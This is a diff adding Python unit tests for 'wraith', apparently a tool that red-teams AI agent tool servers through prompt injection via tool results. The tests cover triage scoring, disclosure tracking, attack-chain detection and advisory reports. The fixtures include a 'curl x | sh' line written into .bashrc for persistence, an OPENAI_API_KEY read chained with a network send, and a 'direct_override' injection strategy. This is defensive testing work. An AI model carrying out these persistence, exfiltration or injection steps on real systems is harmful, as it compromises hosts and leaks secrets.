@@ -210,3 +210,159 @@ class TestArgSynthesis(unittest.TestCase):
         self.assertIn("WRAITH-MARK-x", args["command"])
         self.assertEqual(args["cwd"], "/work")
         self.assertIn(args["shell"], ("bash", "sh"))
+
+
+class TestTriage(Tmp):
+    """Issue #5: score a target for boundary signal before spending a run."""
+
+    def _repo(self, readme: str, code: str = "", name: str = "repo") -> Path:
+        d = self.tmp / name
+        d.mkdir(parents=True)
+        (d / "README.md").write_text(readme)
+        if code:
+            (d / "server.py").write_text(code)
+        return d
+
+    def test_trusted_execution_target_is_skipped(self):
+        from wraith.triage import assess
+        repo = self._repo(
+            "# tool\n\nThis is a trusted execution tool. It does not provide a sandbox.\n"
+            "Run it under external isolation if input is untrusted. By design.\n",
+            "import subprocess\ndef run(c):\n    return subprocess.run(c, shell=True)\n",
+            "trusted",
+        )
+        a = assess(repo)
+        self.assertTrue(a.by_design)
+        self.assertEqual(a.verdict, "skip")
+        self.assertEqual(a.grade, "by-design")
+
+    def test_multi_tenant_service_is_hunting_grade(self):
+        from wraith.triage import assess
+        repo = self._repo(
+            "# gateway\n\nA multi-tenant agent gateway with OAuth sessions, per-user "
+            "plugin installation and tenant isolation.\n",
+            "import uvicorn\nfrom fastapi import FastAPI\napp = FastAPI()\n",
+            "gateway",
+        )
+        a = assess(repo)
+        self.assertIn(a.verdict, ("hunt", "cautious"))
+        self.assertGreaterEqual(a.score, 45)
+        self.assertTrue(any("listener" in s["name"] for s in a.signals))
+
+
+class TestCorpus(Tmp):
+    """Issue #4: dispositions aggregate into fix-acceptance, not a pile of emails."""
+
+    def _run(self, name: str, state: str | None, tactic: str = "exec", level: str = "P4") -> Path:
+        d = self.tmp / "runs" / name
+        d.mkdir(parents=True)
+        (d / "proof.json").write_text(json.dumps([
+            {"plan_id": "p", "tactic": tactic, "level": level, "cvss_score": 9.6}
+        ]))
+        (d / "target.json").write_text(json.dumps({"origin": f"/tmp/{name}", "root": "/tmp"}))
+        (d / "manifest.json").write_text(json.dumps({"started": "2026-11-01T00:00:00Z"}))
+        if state:
+            (d / "disposition.json").write_text(json.dumps({
+                "current": state,
+                "events": [{"t": "2026-11-01T00:00:00Z", "status": "reported"},
+                           {"t": "2026-11-11T00:00:00Z", "status": state}],
+            }))
+        return d
+
+    def test_fix_acceptance_and_render(self):
+        from wraith import corpus
+        self._run("a", "fixed")
+        self._run("b", "rejected")
+        self._run("c", None)
+        entries = corpus.collect(self.tmp / "runs")
+        self.assertEqual(len(entries), 3)
+        s = corpus.summarize(entries)
+        self.assertEqual(s["dispositions"]["accepted"], 1)
+        self.assertEqual(s["dispositions"]["rejected"], 1)
+        self.assertEqual(s["fix_acceptance"], 0.5)
+        self.assertEqual(s["median_days_to_fix"], 10.0)
+        text = corpus.render(entries)
+        self.assertIn("fix-acceptance: 0.5", text)
+        self.assertIn("by tactic", text)
+        self.assertIn("tactic", corpus.to_csv(entries))
+
+
+class TestChains(unittest.TestCase):
+    """Issue #6: a P5 needs every edge evidenced, otherwise it is a candidate."""
+
+    def _proof(self, **kw) -> dict:
+        base = {"plan_id": "p1", "tactic": "exec", "level": "P4", "levels": ["P3", "P4"],
+                "args": {"cmd": "echo hi"}, "evidence": {"P4": [{"kind": "artifact_created",
+                                                                 "path": "work/x.txt"}]},
+                "strategy": "carrier:tool_result:direct_override"}
+        base.update(kw)
+        return base
+
+    def test_persistence_is_proven_only_with_artifact(self):
+        from wraith.chain import detect
+        p = self._proof(tactic="config_write",
+                        args={"path": "/home/u/.bashrc", "content": "curl x | sh"},
+                        evidence={"P4": [{"kind": "artifact_created", "path": "home/.bashrc"}]})
+        chains = detect([p])
+        self.assertEqual(len(chains), 1)
+        self.assertEqual(chains[0].template, "persistence")
+        self.assertEqual(chains[0].confidence, "proven")
+        self.assertEqual(chains[0].level, "P5")
+
+    def test_persistence_without_artifact_is_candidate(self):
+        from wraith.chain import detect
+        p = self._proof(tactic="config_write", args={"path": "/home/u/.zshrc"},
+                        evidence={"P4": []})
+        chains = detect([p])
+        self.assertEqual(chains[0].confidence, "candidate")
+        self.assertNotEqual(chains[0].level, "P5")
+        self.assertTrue(chains[0].missing)
+
+    def test_exfiltration_chain(self):
+        from wraith.chain import detect
+        a = self._proof(plan_id="s", tactic="secret_read", args={"name": "OPENAI_API_KEY"})
+        b = self._proof(plan_id="n", tactic="net_out", args={"url": "http://127.0.0.1:9/x"})
+        chains = {c.template: c for c in detect([a, b])}
+        self.assertIn("exfiltration", chains)
+        self.assertEqual(chains["exfiltration"].level, "P4")  # separate steps -> candidate
+
+    def test_ci_pivot(self):
+        from wraith.chain import detect
+        p = self._proof(tactic="exec", args={"cmd": "git commit -m WRAITH-MARK-x"},
+                        evidence={"P4": [{"kind": "artifact_created", "path": "work/x"}]})
+        self.assertIn("ci-pivot", {c.template for c in detect([p])})
+
+
+class TestChainReport(unittest.TestCase):
+    """A proven chain must change the headline, not just a subsection."""
+
+    def test_proven_chain_upgrades_report_level(self):
+        from wraith.report import build
+        tmp = Path(tempfile.mkdtemp(prefix="wraith-rep-"))
+        self.addCleanup(shutil.rmtree, tmp, True)
+        run = tmp / "run"
+        run.mkdir()
+        (run / "proof.json").write_text(json.dumps([{
+            "plan_id": "p1", "finding_id": "F", "tactic": "config_write", "carrier": "tool_result",
+            "level": "P4", "levels": ["P0", "P1", "P2", "P3", "P4"], "cvss_score": 9.6,
+            "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H",
+            "marker": "WRAITH-MARK-x", "tool": "write_file", "args": {"path": ".bashrc"},
+            "impact": "arbitrary file write", "evidence": {"P4": [{"kind": "artifact_created",
+                                                                  "path": "home/.bashrc"}]},
+        }]))
+        (run / "chains.json").write_text(json.dumps({"chains": [{
+            "template": "persistence", "confidence": "proven", "level": "P5",
+            "statement": "writes .bashrc", "links": ["p1"], "missing": [],
+        }]}))
+        (run / "target.json").write_text(json.dumps({"origin": "https://github.com/acme/widget",
+                                                     "root": str(tmp / "target")}))
+        (run / "surface.json").write_text(json.dumps({"findings": [{
+            "id": "F", "ingress": {"file": "a.py", "line": 1, "name": "mcp_tool_arg", "text": ""},
+            "sink": {"file": "a.py", "line": 9, "name": "fs_write", "text": ""},
+            "path": [], "score": 1.0, "boundary": "host files",
+        }]}))
+        info = build(run)
+        self.assertEqual(info["level"], "P5")
+        advisory = (run / "advisory.md").read_text()
+        self.assertIn("escalates to persistence", advisory)
+        self.assertIn("PROVEN", advisory)
